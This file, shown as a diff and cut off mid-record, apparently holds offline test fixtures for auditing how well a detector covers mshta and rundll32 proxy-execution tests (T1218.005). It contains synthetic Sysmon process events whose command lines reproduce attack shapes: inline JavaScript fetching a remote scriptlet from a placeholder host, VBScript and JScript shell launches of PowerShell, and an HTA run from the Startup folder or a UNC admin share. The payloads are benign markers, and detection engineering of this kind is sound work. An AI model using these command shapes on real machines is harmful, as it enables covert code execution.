@@ -1,0 +1,740 @@
+{
+  "date": "2026-11-16",
+  "scope": "Static source review and offline representative EID1 fixtures; no PoC, URL fetch, VM execution, or detector edits in this script.",
+  "detector_sha256": "2294baed5a860384ae278d292706af316caa10e9758efeee3db421a4660cf93a",
+  "audit_sha256": "85d91d9eee812786540dcdf62f308630108122fd026b173cb6ee707a60056d8b",
+  "sources": {
+    "atomic_markdown": "https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.md",
+    "ath_code": "https://github.com/redcanaryco/AtomicTestHarnesses/blob/master/Windows/TestHarnesses/T1218.005_Mshta/InvokeHTMLApplication.ps1",
+    "ath_older_reference": "https://www.powershellgallery.com/packages/AtomicTestHarnesses/1.9.0.0/Content/TestHarnesses%5CT1218.005_Mshta%5CInvokeHTMLApplication.ps1"
+  },
+  "source_limits": "Web master references are mutable; no current commit pinned in this review. VM's installed ATH version/actual native CLI are unknown. #4, #5, #9 require particular care before a live coverage claim.",
+  "conclusion": "Full coverage of all 10 tests is NOT established. About scheme root gaps reproduced for #7/#8/#10; #8/#10 may alert via M2 if PowerShell child exists. #7 is not rescued by M2 on a direct Rundll32 child. #4 is COM-dependent; #9 .exe cannot be assumed from documentation alone.",
+  "cases": [
+    {
+      "case_id": "01",
+      "qualification": "#1 inline JavaScript, URL replaced with inert fixture domain; hypothetical calc child.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{01}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "mshta.exe javascript:a=(GetObject('script:https://lab.example.invalid/mshta.sct')).Exec();close();",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{01-CHILD}",
+        "Image": "C:\\Windows\\System32\\calc.exe",
+        "OriginalFileName": "calc.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\calc.exe\"",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{01}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [
+        "M1"
+      ],
+      "conditional_child_rules": [],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": true,
+        "inline_script": true,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "02",
+      "qualification": "#2 VBScript scheme; substituted lab path, child only if execution succeeds.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{02}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "mshta vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"powershell -noexit -file C:\\Users\\Quy\\lab\\powershell.ps1\"\":close\")",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{02-CHILD}",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{02}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [
+        "M1"
+      ],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": true,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "03",
+      "qualification": "#3 resolved default user path; HTA content itself is not executed.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{03}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "mshta \"C:\\Users\\Quy\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\T1218.005.hta\"",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{03-CHILD}",
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "OriginalFileName": "cmd.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{03}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [
+        "M1"
+      ],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "C:\\Users\\Quy\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\T1218.005.hta",
+        "target_path_class": "user_writable",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "04",
+      "qualification": "#4 conservative COM-activation shape, NOT a captured or guaranteed CLI. ATH loads a moniker via DCOM, bypassing its prepared command string; root arguments need VM verification.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{04}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\mshta.exe\" -Embedding",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{04-CHILD}",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{04}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "05",
+      "qualification": "#5 mshta activation after explorer double-click simulation; assumes file resolves under Users. Exact native CLI needs VM verification.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{05}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\mshta.exe\" \"C:\\Users\\Quy\\lolbins-lab\\Test.hta\"",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{05-CHILD}",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{05}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [
+        "M1"
+      ],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "C:\\Users\\Quy\\lolbins-lab\\Test.hta",
+        "target_path_class": "user_writable",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "06",
+      "qualification": "#6 URI shape; inert fixture domain substituted, child conditional.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{06}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\mshta.exe\" \"https://lab.example.invalid/T1218.005.hta\"",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{06-CHILD}",
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "OriginalFileName": "cmd.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{06}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [
+        "M1"
+      ],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": true,
+        "inline_script": false,
+        "target_path": "https://lab.example.invalid/T1218.005.hta",
+        "target_path_class": "url",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "07",
+      "qualification": "#7 default About/JScript uses rundll32, not mshta; assembled from ATH source and fixed child marker.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{07}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "rundll32.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\rundll32.exe\" about:\"\\..\\mshtml,RunHTMLApplication \"%3Chta:application%3E%3Cscript%20language=\"JScript\"%3Ea=new%20ActiveXObject(\"WScript.Shell\");a.Run(\"powershell.exe%20-nop%20-Command%20Write-Host%2000000000-0000-0000-0000-000000000001;%20Start-Sleep%20-Seconds%202;%20exit\",0,true);close();%3C/script%3E",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{07-CHILD}",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\rundll32.exe",
+        "ParentProcessGuid": "{07}",
+        "ParentCommandLine": "C:\\Windows\\System32\\rundll32.exe"
+      },
+      "root_only_rules": [],
+      "conditional_child_rules": [],
+      "root_features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->rundll32.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "08",
+      "qualification": "#8 default About/JScript assembled from ATH source; child modeled conditionally.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{08}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\mshta.exe\" \"about:<hta:application><script language=\"JScript\">a=new%20ActiveXObject(\"WScript.Shell\");a.Run(\"powershell.exe%20-nop%20-Command%20Write-Host%2000000000-0000-0000-0000-000000000001;%20Start-Sleep%20-Seconds%202;%20exit\",0,true);close();</script>'\"",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{08-CHILD}",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{08}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "09",
+      "qualification": "#9 inspected ATH implementation retains default Test.hta name even for TemplatePE. PE content does not imply .exe filename. VM module version unverified.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{09}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\mshta.exe\" \"\\\\DESKTOP-4PC6QO4\\C$\\Users\\Quy\\lolbins-lab\\Test.hta\"",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{09-CHILD}",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{09}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [
+        "M1"
+      ],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "\\\\DESKTOP-4PC6QO4\\C$\\Users\\Quy\\lolbins-lab\\Test.hta",
+        "target_path_class": "unc",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "10",
+      "qualification": "#10 About/VBScript command shape from Atomic markdown, including its %2 0 spelling; execution/decoding untested.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{10}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "mshta.exe \"about:<hta:application><script language=\"VBScript\">Close(Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run%2 0\"\"powershell.exe%2 0-nop%2 0-Command%2 0Write-Host%2 0Hello,%20MSHTA!;Start-Sleep%2 0-Seconds%2 05\"\"\"))</script>'\"",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{10-CHILD}",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{10}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "04-unc-visible-control",
+      "qualification": "If #4's actual CLI exposes the .hta UNC path, M1 can match. This is an alternative shape, not evidence DCOM produces it.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{04-unc-visible-control}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\mshta.exe\" \"\\\\DESKTOP-4PC6QO4\\C$\\Users\\Quy\\lolbins-lab\\Test.hta\"",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{04-unc-visible-control-CHILD}",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{04-unc-visible-control}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [
+        "M1"
+      ],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "\\\\DESKTOP-4PC6QO4\\C$\\Users\\Quy\\lolbins-lab\\Test.hta",
+        "target_path_class": "unc",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "05-relative-control",
+      "qualification": "Relative HTA path falls into path_class other; do not assume M1 from filename alone.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{05-relative-control}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "mshta Test.hta",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{05-relative-control-CHILD}",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{05-relative-control}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "Test.hta",
+        "target_path_class": "other",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    },
+    {
+      "case_id": "09-exe-control",
+      "qualification": "ATH documentation mentions cmd_with_hta.exe, whereas inspected implementation defaults Test.hta. Models extension-related gap only, NOT guaranteed #9 default.",
+      "root_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{09-exe-control}",
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "OriginalFileName": "mshta.exe",
+        "CommandLine": "mshta \"\\\\DESKTOP-4PC6QO4\\C$\\Users\\Quy\\lab\\cmd_with_hta.exe\"",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentProcessGuid": "{LAUNCHER}",
+        "ParentCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "hypothetical_child_event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-AUDIT",
+        "ProcessGuid": "{09-exe-control-CHILD}",
